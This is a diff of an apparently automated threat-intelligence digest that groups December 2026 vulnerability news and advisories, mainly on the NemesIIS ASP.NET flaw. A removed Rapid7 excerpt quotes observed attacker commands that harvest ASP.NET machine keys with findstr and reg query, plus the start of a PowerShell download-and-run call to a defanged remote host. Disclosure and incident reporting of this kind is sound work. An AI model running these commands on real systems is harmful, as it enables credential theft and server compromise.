+  - Title: Microsoft Patches Critical ASP.NET Flaw (9.8) Enabling Unauthenticated RCE via One HTTP Request
+  - Published: 2026-12-09T06:42:54+00:00
+  - Link: https://thehackernews.com/2026/12/critical-microsoft-aspnet-flaw-enables.html
+  - Summary: A critical vulnerability in classic ASP.NET, the web framework that runs on the .NET Framework, allows attackers to run code without logging in on unpatched Internet Information Services (IIS) servers that have ASP.NET enabled. Microsoft fixed the flaw, tracked as CVE-2026-142748 and called NemesIIS, in yesterday's monthly security updates. The researchers have since published full technical
+- **Wiz Research** (cloud_identity_infrastructure)
+  - Title: NemesIIS - Critical ASP.NET Remote Code Execution Vulnerability (CVE-2026-142748): Everything you need to know
+  - Published: 2026-12-09T11:55:05+00:00
+  - Link: https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability
+  - Summary: Detect and mitigate NemesIIS (CVE-2026-142748): A remote code execution vulnerability in Microsoft .NET Framework runtime compilation.
+- **NCSC UK** (government_authoritative)
+  - Title: Active exploitation of vulnerability affecting Microsoft .NET Framework ASP.NET
+  - Published: 2026-12-09T12:00:00+00:00
+  - Link: https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet
+  - Summary: The NCSC is urging UK organisations to take immediate action to mitigate CVE-2026-142748, a critical vulnerability affecting Microsoft .NET Framework ASP.NET.
+- **Canadian Centre for Cyber Security** (government_authoritative)
+  - Title: AL26-030 - Critical vulnerability impacting Microsoft .NET Framework and ASP.NET - CVE-2026-142748
+  - Published: 2026-12-09T16:00:36+00:00
+  - Link: https://cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748
+- **Huntress** (detection_response_operations)
+  - Title: Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET
+  - Published: 2026-12-09T14:30:00+00:00
+  - Link: https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - Summary: Huntress is seeing exploitation of NemesIIS (CVE-2026-142748) on IIS servers. Here is what we observed, how to hunt for it, and what to patch.
+- **Microsoft Security Update Guide** (vendor_security_advisories)
+  - Title: CVE-2026-142748 .NET Framework Remote Code Execution Vulnerability
+  - Published: 2026-12-09T16:00:00+00:00
+  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748
+  - Summary: Removed incorrectly added rows from the Security Updates table. This is an informational change only.
+- **Security Risk Advisors** (detection_response_operations)
+  - Title: NemesIIS: One unauthenticated web request can run code on IIS servers
+  - Published: 2026-12-09T19:51:32+00:00
+  - Link: https://sra.io/blog/nemesiis-one-unauthenticated-web-request-can-run-code-on-iis-servers/
+  - Summary: CVE-2026-142748 (NemesIIS) lets one unauthenticated web request run code on Windows IIS servers that host ASP.NET Framework. Patch, detection, WAF, and hunting guidance from SRA. The post NemesIIS: One unauthenticated web request can run code on IIS servers appeared first on Security Risk Advisors .
+- **Aikido Security** (software_supply_chain)
+  - Title: NemesIIS: Critical IIS and ASP.NET RCE, affected versions and how to fix it (CVE-2026-142748)
+  - Published: 2026-12-09T02:09:00+00:00
+  - Link: https://www.aikido.dev/blog/nemesiis
+  - Summary: NemesIIS (CVE-2026-142748) lets one unauthenticated request run code on IIS with ASP.NET. See affected Windows and .NET Framework versions and how to fix it. Category: Vulnerabilities & Threats
+- **GreyNoise** (cloud_identity_infrastructure)
+  - Title: ThreatWatch: NemesIIS (CVE-2026-142748) Tracker
+  - Published: 2026-12-09T00:00:00+00:00
+  - Link: https://www.greynoise.io/blog/threatwatch-nemesiis-cve-2026-142748-tracker
+  - Summary: GreyNoise is tracking threat activity assessed to be related to CVE-2026-142748, also known as NemesIIS: IPs targeting the vulnerability, IPs focused on Microsoft IIS and Exchange, and the disclosure timeline.
+- **Help Net Security** (cyber_news_breach_reporting)
+  - Title: Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange (CVE-2026-142748)
+  - Published: 2026-12-09T11:55:49+00:00
+  - Link: https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/
+  - Summary: Marking the last Patch Tuesday of 2026, Microsoft released fixes and/or mitigations for over 1,300 vulnerabilities, including “NemesIIS” (CVE-2026-142748) – a critical bug that, according to VulnCheck, affects millions of internet-facing hosts and “provides a refreshingly straightforward path to exploitation”. About NemesIIS CVE-2026-142748 is a pre-authentication remote code execution vulnerability affecting Microsoft’s IIS web server and “classic” ASP.NET, a server-side framework for building websites, web apps and web services, which is part of the Microsoft … More → The post Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange (CVE-2026-142748) appeared first on Help Net Security .
+- **SecurityWeek** (cyber_news_breach_reporting)
+  - Title: Microsoft ‘NemesIIS’ Vulnerability Exploited Within Hours of Disclosure
+  - Published: 2026-12-09T11:41:47+00:00
+  - Link: https://www.securityweek.com/microsoft-nemesiis-vulnerability-exploited-within-hours-of-disclosure/
+  - Summary: Tracked as CVE-2026-142748, the security defect could allow unauthenticated attackers to execute code remotely. The post Microsoft ‘NemesIIS’ Vulnerability Exploited Within Hours of Disclosure appeared first on SecurityWeek .
+- **BleepingComputer** (cyber_news_breach_reporting)
+  - Title: NemesIIS flaw exposes Microsoft IIS servers to zero-click attacks
+  - Published: 2026-12-09T09:00:37+00:00
+  - Link: https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/
+  - Summary: A critical vulnerability dubbed NemesIIS (CVE-2026-142748) in Microsoft's Internet Information Services (IIS) web server and ASP.NET can be exploited with a single unauthenticated HTTP request to breach corporate applications built on them, from Exchange email to RD Web Access and Citrix remote access portals. [...]
+
 ### Cluster 480a419669 — score 39
 
 - Title: IIS2Bleed: Windows HTTP.sys Flaw Chains Memory Leak Into Unauthenticated RCE on IIS Servers
@@ -1507,16 +1662,16 @@ A high-severity vulnerability (CVE-2026-145705, CVSS 7.5 information disclosure 
   - Published: 2026-12-09T12:17:48+00:00
   - Link: https://orca.security/resources/blog/iis2bleed-windows-http-sys-flaw-chains-memory-leak-into-unauthenticated-rce-on-iis-servers/
   - Summary: A high-severity vulnerability (CVE-2026-145705, CVSS 7.5 information disclosure / 9.8 full chain) was disclosed affecting Windows HTTP.sys and IIS servers across all supported Windows Server and desktop versions, allowing attackers to leak server memory and chain the exposed secrets into unauthenticated remote code execution. Due to the potential for full infrastructure compromise on internet-facing IIS […]
-- **The Hacker News** (cyber_news_breach_reporting)
-  - Title: IIS2Bleed: Researchers Turn 7.5-Rated Windows Flaw Into Unauthenticated RCE on IIS Servers
-  - Published: 2026-12-09T07:04:21+00:00
-  - Link: https://thehackernews.com/2026/12/iis2bleed-researchers-turn-75-rated.html
-  - Summary: A flaw in HTTP.sys, the Windows driver that answers web requests for IIS, can leak a server's memory to anyone who can reach it over the network. Researchers at the security companies HWG Sababa and Equixly demonstrated in a lab that the leak can expose an ASP.NET application's cryptographic keys, allowing an attacker to run commands without logging in. Microsoft fixed the flaw, tracked as
 - **Microsoft Security Update Guide** (vendor_security_advisories)
   - Title: CVE-2026-139923 Windows Kernel Remote Code Execution Vulnerability
   - Published: 2026-12-08T16:00:00+00:00
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139923
   - Summary: Heap-based buffer overflow in Windows Kernel allows an unauthorized attacker to execute code with a physical attack.
+- **The Hacker News** (cyber_news_breach_reporting)
+  - Title: IIS2Bleed: Researchers Turn 7.5-Rated Windows Flaw Into Unauthenticated RCE on IIS Servers
+  - Published: 2026-12-09T07:04:21+00:00
+  - Link: https://thehackernews.com/2026/12/iis2bleed-researchers-turn-75-rated.html
+  - Summary: A flaw in HTTP.sys, the Windows driver that answers web requests for IIS, can leak a server's memory to anyone who can reach it over the network. Researchers at the security companies HWG Sababa and Equixly demonstrated in a lab that the leak can expose an ASP.NET application's cryptographic keys, allowing an attacker to run commands without logging in. Microsoft fixed the flaw, tracked as
 - **BleepingComputer** (cyber_news_breach_reporting)
   - Title: Windows IIS2Bleed flaw lets hackers steal ASP.NET keys, gain RCE
   - Published: 2026-12-09T15:52:58+00:00
@@ -1528,102 +1683,7 @@ A high-severity vulnerability (CVE-2026-145705, CVSS 7.5 information disclosure 
   - Link: https://securityaffairs.com/205069/hacking/iis2bleed-how-an-http-2-crash-in-windows-became-remote-code-execution-on-iis.html
   - Summary: Researchers turned a Windows http.sys crash, tracked as CVE-2026-145705 (iis2bleed), into remote code execution on IIS by leaking a machineKey. The iis2bleed vulnerability (CVE-2026-145705) turns a Windows Server crash flaw into a potential way to expose sensitive data from IIS websites. Researchers at HWG Sababa discovered in November that a single HTTP/2 request could crash […]
 
-### Cluster 0c745c5279 — score 38
-
-- Title: NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework
-- Source: Rapid7 (offensive_vulnerability_research)
-- Published: 2026-12-09T10:44:57+00:00
-- Link: https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
-- Fetch status: ok
-- Member count: 12
-- Corroborating source count: 11
-- Strong signals: CVE-2026-142748
-
-#### Cluster taxonomy (union across members)
-- threat_categories: active_exploitation
-- affected_products: Microsoft SharePoint
-- cve_ids: CVE-2026-142748
-- urgency_signals: actively_exploited, no_patch_yet, poc_available, preauth_unauth
-- content_type: news_report, vulnerability_disclosure
-- confidence_tier: tier_1_government, tier_1_offensive_research, tier_2_operator, tier_4_news, tier_5_chatter
-
-#### Primary article taxonomy
-- threat_categories: active_exploitation
-- cve_ids: CVE-2026-142748
-- urgency_signals: preauth_unauth, poc_available
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_offensive_research
-
-#### Summary
-
-```
-Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states t
-```
-
-#### Full body
-
-```
-Emergent Threat Response NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Rapid7 Dec 9, 2026 | Last updated on Dec 9, 2026 | 7 min read NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework Table of contents Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states that exploitation had not been detected at the time of publication, but assesses future exploitation as more likely. On December 9, GreyNoise reported in-the-wild exploitation, while Previdian and watchTowr reported exploitation attempts. Searchlight Cyber released its full technical analysis after GreyNoise's observation and VulnCheck's publication of proof-of-concept (PoC) material . According to Microsoft , specially crafted characters in a request path can escape compiler directives in source generated during ASP.NET dynamic compilation, enabling unauthenticated remote code execution against vulnerable systems. Given the critical severity, unauthenticated network attack vector, public technical details, and reported exploitation, Rapid7 recommends applying Microsoft’s security updates on an emergency basis, outside of normal patch cycles, and investigating affected internet-facing systems for signs of compromise. Rapid7 observed exploitation At all impacted customers, Rapid7 observed the execution of enumeration commands to confirmation exploitation: cmd /c whoami&echo RCE:&set /a <8 digits>-1 cmd /c echo NEMESIIS-RCE:<token>-<HOST>$&whoami Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch. Rapid7 observed activity after the execution of the original enumeration commands wherein a request was sent to the target endpoint which was responsible for the enumeration and collection of ASP.NET machine keys, see sample command line below: C:\Windows\System32\cmd.exe /c (echo NEMESIIStzfn900&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&echo NEMESIIStzfn901&findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&echo NEMESIIStzfn902&whoami /user&echo NEMESIIStzfn903&reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) > C:\WINDOWS\TEMP\o_yvsho6.txt 2>&1 The output file was retrieved and confirmed to hold data such as the SID of the compromised entity, along with the full AutoGenKeyV4 Machine key, which could be used for further exploitation/persistence within the target network. findstr /s /i /c:machineKey C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\*.config reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s C:\Windows\TEMP\o_<6 chars>.txt Cobalt Strike deployment In some environments, Rapid7 observed the threat actor execute PowerShell to initiate a connection to a remote server: (IEX ((new-object net.webclient).downloadstring('hxxp[://]3
-```
-
-#### Corroborating sources (11)
-
-- **Rapid7** (offensive_vulnerability_research)
-  - Title: NemesIIS (CVE-2026-142748): Critical Unauthenticated Remote Code Execution In Microsoft .NET Framework
-  - Published: 2026-12-09T10:44:57+00:00
-  - Link: https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework
-  - Summary: Overview On December 8, 2026, Microsoft published a security advisory for CVE-2026-142748 , a critical code injection vulnerability affecting ASP.NET on Microsoft .NET Framework. The vulnerability, dubbed NemesIIS, has a CVSSv3.1 score of 9.8 and is classified as improper control of generation of code ( CWE-94 ). An unauthenticated attacker can send a specially crafted HTTP request to an affected application that uses ASP.NET runtime compilation, and execute code with the permissions of the web application, without user interaction. CVE-2026-142748 was added to CISA KEV on December 9, 2026. The issue is in the ASP.NET runtime compilation pipeline rather than a specific application. Microsoft notes that third-party applications and frameworks that use this pipeline may also be affected. Microsoft's CVE FAQ states that .NET 5+ and .NET Core are not affected. Searchlight Cyber separately identifies ASP.NET Core as outside the vulnerability's scope. Microsoft's December 8 advisory states t
-- **GBHackers** (cyber_news_breach_reporting)
-  - Title: Critical Microsoft IIS NemesIIS Vulnerability Actively Exploited in the Wild
-  - Published: 2026-12-09T12:28:49+00:00
-  - Link: https://gbhackers.com/critical-microsoft-iis-nemesiis-vulnerability/
-  - Summary: Security researchers reported attempts to exploit the NemesIIS vulnerability on December 9, 2026, just one day after Microsoft released a patch for a critical remote code execution flaw affecting Internet Information Services (IIS) servers running classic ASP.NET. This vulnerability, tracked as CVE-2026-142748, has a CVSS base score of 9.8 and allows an attacker to execute […] The post Critical Microsoft IIS NemesIIS Vulnerability Actively Exploited in the Wild appeared first on GBHackers Security | #1 Globally Trusted Cyber Security News Platform .
-- **The Hacker News** (cyber_news_breach_reporting)
-  - Title: Microsoft Patches Critical ASP.NET Flaw (9.8) Enabling Unauthenticated RCE via One HTTP Request
-  - Published: 2026-12-09T06:42:54+00:00
-  - Link: https://thehackernews.com/2026/12/critical-microsoft-aspnet-flaw-enables.html
-  - Summary: A critical vulnerability in classic ASP.NET, the web framework that runs on the .NET Framework, allows attackers to run code without logging in on unpatched Internet Information Services (IIS) servers that have ASP.NET enabled. Microsoft fixed the flaw, tracked as CVE-2026-142748 and called NemesIIS, in yesterday's monthly security updates. The researchers have since published full technical
-- **Wiz Research** (cloud_identity_infrastructure)
-  - Title: NemesIIS - Critical ASP.NET Remote Code Execution Vulnerability (CVE-2026-142748): Everything you need to know
-  - Published: 2026-12-09T11:55:05+00:00
-  - Link: https://www.wiz.io/blog/cve-2026-142748-asp-net-framework-remote-code-execution-vulnerability
-  - Summary: Detect and mitigate NemesIIS (CVE-2026-142748): A remote code execution vulnerability in Microsoft .NET Framework runtime compilation.
-- **NCSC UK** (government_authoritative)
-  - Title: Active exploitation of vulnerability affecting Microsoft .NET Framework ASP.NET
-  - Published: 2026-12-09T12:00:00+00:00
-  - Link: https://www.ncsc.gov.uk/news/active-exploitation-of-vulnerability-affecting-microsoft-net-framework-aspnet
-  - Summary: The NCSC is urging UK organisations to take immediate action to mitigate CVE-2026-142748, a critical vulnerability affecting Microsoft .NET Framework ASP.NET.
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: AL26-030 - Critical vulnerability impacting Microsoft .NET Framework and ASP.NET - CVE-2026-142748
-  - Published: 2026-12-09T16:00:36+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/al26-030-critical-vulnerability-impacting-microsoft-net-framework-aspnet-cve-2026-142748
-- **Aikido Security** (software_supply_chain)
-  - Title: NemesIIS: Critical IIS and ASP.NET RCE, affected versions and how to fix it (CVE-2026-142748)
-  - Published: 2026-12-09T02:09:00+00:00
-  - Link: https://www.aikido.dev/blog/nemesiis
-  - Summary: NemesIIS (CVE-2026-142748) lets one unauthenticated request run code on IIS with ASP.NET. See affected Windows and .NET Framework versions and how to fix it. Category: Vulnerabilities & Threats
-- **GreyNoise** (cloud_identity_infrastructure)
-  - Title: ThreatWatch: NemesIIS (CVE-2026-142748) Tracker
-  - Published: 2026-12-09T00:00:00+00:00
-  - Link: https://www.greynoise.io/blog/threatwatch-nemesiis-cve-2026-142748-tracker
-  - Summary: GreyNoise is tracking threat activity assessed to be related to CVE-2026-142748, also known as NemesIIS: IPs targeting the vulnerability, IPs focused on Microsoft IIS and Exchange, and the disclosure timeline.
-- **Help Net Security** (cyber_news_breach_reporting)
-  - Title: Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange (CVE-2026-142748)
-  - Published: 2026-12-09T11:55:49+00:00
-  - Link: https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/
-  - Summary: Marking the last Patch Tuesday of 2026, Microsoft released fixes and/or mitigations for over 1,300 vulnerabilities, including “NemesIIS” (CVE-2026-142748) – a critical bug that, according to VulnCheck, affects millions of internet-facing hosts and “provides a refreshingly straightforward path to exploitation”. About NemesIIS CVE-2026-142748 is a pre-authentication remote code execution vulnerability affecting Microsoft’s IIS web server and “classic” ASP.NET, a server-side framework for building websites, web apps and web services, which is part of the Microsoft … More → The post Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange (CVE-2026-142748) appeared first on Help Net Security .
-- **SecurityWeek** (cyber_news_breach_reporting)
-  - Title: Microsoft ‘NemesIIS’ Vulnerability Exploited Within Hours of Disclosure
-  - Published: 2026-12-09T11:41:47+00:00
-  - Link: https://www.securityweek.com/microsoft-nemesiis-vulnerability-exploited-within-hours-of-disclosure/
-  - Summary: Tracked as CVE-2026-142748, the security defect could allow unauthenticated attackers to execute code remotely. The post Microsoft ‘NemesIIS’ Vulnerability Exploited Within Hours of Disclosure appeared first on SecurityWeek .
-- **BleepingComputer** (cyber_news_breach_reporting)
-  - Title: NemesIIS flaw exposes Microsoft IIS servers to zero-click attacks
-  - Published: 2026-12-09T09:00:37+00:00
-  - Link: https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/
-  - Summary: A critical vulnerability dubbed NemesIIS (CVE-2026-142748) in Microsoft's Internet Information Services (IIS) web server and ASP.NET can be exploited with a single unauthenticated HTTP request to breach corporate applications built on them, from Exchange email to RD Web Access and Citrix remote access portals. [...]
-
-### Cluster 023e568f97 — score 37
+### Cluster 023e568f97 — score 36
 
 - Title: TeamViewer has patched a critical CVSS 10.0 vulnerability chain that could allow remote code execution over a network on affected TeamViewer deployments.
 - Source: Security Risk Advisors (detection_response_operations)
@@ -1863,51 +1923,6 @@ Overview Nginx2root, disclosed on November 18, 2026, is a set of RCE vulnerabili
   - Link: https://thehackernews.com/2026/12/linux-issues-2300-cve-notices-in-2.html
   - Summary: A nine-year-old flaw in the Linux kernel allows an unprivileged local user to take over a TCP port that another user's service is listening on, so new connections intended for that service reach the attacker instead. The bug, tracked as CVE-2026-143532, was announced on the kernel's CVE list at the close of a two-week stretch, November 24 to December 7, in which the project issued more than
 
-### Cluster b6edd3d746 — score 26
-
-- Title: Django4Shell (CVE-2026-124827): Critical GeoDjango RasterField Flaw Enables Remote Code Execution
-- Source: Orca Security Research (cloud_identity_infrastructure)
-- Published: 2026-12-02T18:07:26+00:00
-- Link: https://orca.security/resources/research/django4shell-cve-2026-124827-critical-geodjango-rasterfield-flaw-enables-remote-code-execution/
-- Fetch status: ok
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-124827
-
-#### Cluster taxonomy (union across members)
-- threat_categories: data_breach
-- cve_ids: CVE-2026-124827, CVE-2026-15307, CVE-2026-87890
-- urgency_signals: critical_cvss
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_2_operator
-
-#### Primary article taxonomy
-- threat_categories: data_breach
-- cve_ids: CVE-2026-124827, CVE-2026-87890, CVE-2026-15307
-- urgency_signals: critical_cvss
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_2_operator
-
-#### Summary
-
-```
-A critical vulnerability (CVE-2026-124827, CVSS 9.0) was disclosed affecting Django’s GeoDjango module, allowing attackers to write arbitrary files to the server and potentially achieve remote code execution via crafted raster data assigned to RasterField. Due to the potential for full server compromise, immediate patching is strongly recommended. Django4Shell at a glance What is the Django4Shell […]
-```
-
-#### Full body
-
-```
-A critical vulnerability (CVE-2026-124827, CVSS 9.0) was disclosed affecting Django’s GeoDjango module, allowing attackers to write arbitrary files to the server and potentially achieve remote code execution via crafted raster data assigned to RasterField. Due to the potential for full server compromise, immediate patching is strongly recommended. Django4Shell at a glance CVE: CVE-2026-124827 (“Django4Shell”) Severity: Critical, CVSS 9.0 Affected component: GeoDjango contrib module, RasterField (PostGIS backend) Vulnerable versions: Django main, 6.1.x before 6.1.4, 6.0.x before 6.0.11, 5.2.x before 5.2.20 Fixed versions: Django 6.1.4, 6.0.11, 5.2.20 Impact: Arbitrary file write, potential remote code execution Authentication required: Staff-level Proof of concept: Publicly available through the researcher’s disclosure Released: December 2, 2026 Django security release What is the Django4Shell vulnerability? The issue originates from Django’s GeoDjango RasterField component, where insufficient validation of user-controlled raster data leads to arbitrary file writes on the server. By assigning crafted JSON raster input with a user-controlled “name” parameter and a non-default GDAL driver, attackers can write files to any writable path on the system, potentially achieving remote code execution through multiple vectors. Staff-level authentication is required to exploit this issue. At the time of writing, proof-of-concept details are publicly available through the researcher’s disclosure, and the vulnerability has been dubbed “Django4Shell” due to its severity and similarity to past shell-class vulnerabilities. Why this is the third fix for the same attack surface Notably, CVE-2026-124827 is an incomplete fix for CVE-2026-87890 (patched October 2026), which was itself an incomplete fix for CVE-2026-15307 (patched August 2026). The protections from earlier patches do not extend to the RasterField assignment path, making this a persistent and recurring attack surface that the Django team has now addressed more thoroughly. Which Django versions are affected? The following components are affected: Django’s GeoDjango contrib module with RasterField (PostGIS backend), across: Django main Django 6.1.x before 6.1.4 Django 6.0.x before 6.0.11 Django 5.2.x before 5.2.20 These components are used by any Django application that leverages geographic data capabilities, particularly when RasterField is exposed via the Django admin, ModelForms, or writable model serializers. The flaw is reachable in common configurations because RasterField falls back to the CharField form field, and GDAL with the EHdr driver is near-universal in GeoDjango deployments. How can attackers exploit CVE-2026-124827? Exploitation scenarios are severe and varied. The attacker controls the target path, file content, and filename through the crafted JSON raster body, and exploitation does not require database interaction or a call to model.save(). Attackers can: Drop a sitecustomize.py file into the working directory, which executes at interpreter startup on the next reload or fork Write .pth files into site-packages Overwrite application source code Deploy web shells to static directories Corrupt configuration files What is the impact of a successful Django4Shell attack? Successful exploitation could allow attackers to execute arbitrary code on the server, overwrite critical application files, and potentially pivot to deeper infrastructure compromise, leading to service disruption or data exposure. The severity and ease of exploitation makes this vulnerability high risk, especially in internet-facing Django deployments. How to patch and mitigate CVE-2026-124827 Users should upgrade immediately to Django 6.1.4, 6.0.11, or 5.2.20 depending on their release branch. The fix changes RasterField behavior in two ways: RasterField now defaults editable to False, excluding it from ModelForms unless explicitly included. Assigning a dict or JSON string with a non-default GDAL driver
-```
-
-#### Corroborating sources (1)
-
-- **Orca Security Research** (cloud_identity_infrastructure)
-  - Title: Django4Shell (CVE-2026-124827): Critical GeoDjango RasterField Flaw Enables Remote Code Execution
-  - Published: 2026-12-02T18:07:26+00:00
-  - Link: https://orca.security/resources/research/django4shell-cve-2026-124827-critical-geodjango-rasterfield-flaw-enables-remote-code-execution/
-  - Summary: A critical vulnerability (CVE-2026-124827, CVSS 9.0) was disclosed affecting Django’s GeoDjango module, allowing attackers to write arbitrary files to the server and potentially achieve remote code execution via crafted raster data assigned to RasterField. Due to the potential for full server compromise, immediate patching is strongly recommended. Django4Shell at a glance What is the Django4Shell […]
-
 ### Cluster 9af7e5894f — score 24
 
 - Title: CISA Adds One Known Exploited Vulnerability to Catalog
@@ -2000,7 +2015,7 @@ Page content Agents can rapidly exploit unpatched vulnerabilities to compromise 
   - Link: https://blog.trailofbits.com/2026/12/08/a-patching-playbook-built-from-500-merged-fixes/
   - Summary: Agents can rapidly exploit unpatched vulnerabilities to compromise the systems you depend on. Today we’re sharing a patching playbook that helps you build, test, and review fixes more quickly, leading to faster merges that narrow the window for exploitation. We created the playbook using lessons we’ve learned from our work on Patch the Planet, which has produced over 500 merged fixes for critical open-source software like PHP, Node.js, SQLite, and OpenSSL. At its core are plugins that streamline the essential workflows involved in patching: reproducing bugs, proving repairs, checking for regressions, and packaging evidence for reviewers. Before you start, do the following: Apply for Daybreak access . Choose one confirmed or suspected bug from your backlog to use with this workflow as a starting point. Install the skills. Add patching-bugs , regression-hunt , and review-walkthrough from the Trail of Bits skills marketplace as well as $threat-model from OpenAI. Prepare the repository. St
 
-### Cluster 3edf338593 — score 22
+### Cluster 3edf338593 — score 21
 
 - Title: Weekly Vulnerability Prioritization Report
 - Source: Flashpoint (ransomware_ecrime_financial_crime)
@@ -2012,13 +2027,13 @@ Page content Agents can rapidly exploit unpatched vulnerabilities to compromise 
 - Strong signals: Drupal
 
 #### Cluster taxonomy (union across members)
-- threat_categories: active_exploitation, ransomware_extortion, zero_day
+- threat_categories: active_exploitation, mfa_bypass, phishing_social_eng, ransomware_extortion, web_shell_backdoor, zero_day
 - affected_industries: critical_infrastructure
-- affected_products: Drupal, Google Cloud, Google/Gemini, cPanel
+- affected_products: Drupal, Google Cloud, Google/Gemini, Microsoft 365, cPanel
 - cve_ids: CVE-2026-120705, CVE-2026-129243, CVE-2026-132165, CVE-2026-136716, CVE-2026-87887
-- urgency_signals: preauth_unauth, zero_day
+- urgency_signals: zero_day
 - content_type: news_report, vulnerability_disclosure
-- confidence_tier: tier_2_operator, tier_3_analysis, tier_5_chatter
+- confidence_tier: tier_2_operator, tier_3_analysis
 
 #### Primary article taxonomy
 - threat_categories: zero_day, active_exploitation
@@ -2047,11 +2062,11 @@ Weekly Vulnerability Prioritization Report In this week's report, covering Novem
   - Published: 2026-12-08T19:26:40+00:00
   - Link: https://flashpoint.io/blog/weekly-vulnerability-prioritization-report/
   - Summary: In this week's report, covering November 27–December 3, 2026, Flashpoint analysts examine an exploited Acronis zero-day, newly exploited vulnerabilities affecting Drupal and GeoServer, and threat actor interest in Joomla vulnerabilities. The post Weekly Vulnerability Prioritization Report appeared first on Flashpoint .
-- **StepSecurity** (software_supply_chain)
-  - Title: Fail2Install (CVE-2026-132165): Drupal Installer Flaw Lets Attackers Take Over Sites and Run Code
-  - Published: 2026-12-02T18:57:39+00:00
-  - Link: https://www.stepsecurity.io/blog/fail2install-cve-2026-132165
-  - Summary: Drupal CVE-2026-132165 (Fail2Install) is an unauthenticated installer flaw that can reinstall a live site and run code. We reproduced the re-entry, confirmed the fix, and show how to detect and block it.
+- **Huntress** (detection_response_operations)
+  - Title: Drupal Webshell Attack Builds a Microsoft 365 Phishing Page
+  - Published: 2026-12-09T14:00:00+00:00
+  - Link: https://www.huntress.com/blog/drupal-webshell-attack
+  - Summary: Drupal admin login led to a fake module, a webshell, and a Microsoft 365 AiTM phishing page on the victim's own site. See the chain and how to stop it.
 - **Google Cloud Security** (cloud_identity_infrastructure)
   - Title: What’s new with Google Cloud
   - Published: 2026-12-04T17:00:00+00:00
@@ -2063,7 +2078,126 @@ Weekly Vulnerability Prioritization Report In this week's report, covering Novem
   - Link: https://risky.biz/RBNEWS642/
   - Summary: The NSA urges an immediate transition to post quantum algorithms, hackers breach a New Zealand Ministry of Foreign Affairs system, the UK will ban critical infrastructure ransomware payments, and Drupal’s parent company gets hacked.
 
-### Cluster b92177540d — score 21
+### Cluster 341f3e3d59 — score 21
+
+- Title: Ivanti warns of max-severity ITSM remote code execution flaw
+- Source: BleepingComputer (cyber_news_breach_reporting)
+- Published: 2026-12-09T10:50:25+00:00
+- Link: https://www.bleepingcomputer.com/news/security/ivanti-warns-of-max-severity-itsm-remote-code-execution-flaw/
+- Fetch status: ok
+- Member count: 6
+- Corroborating source count: 5
+- Strong signals: Ivanti
+
+#### Cluster taxonomy (union across members)
+- threat_categories: active_exploitation, ransomware_extortion, zero_day
+- affected_industries: manufacturing_industrial
+- affected_products: Ivanti
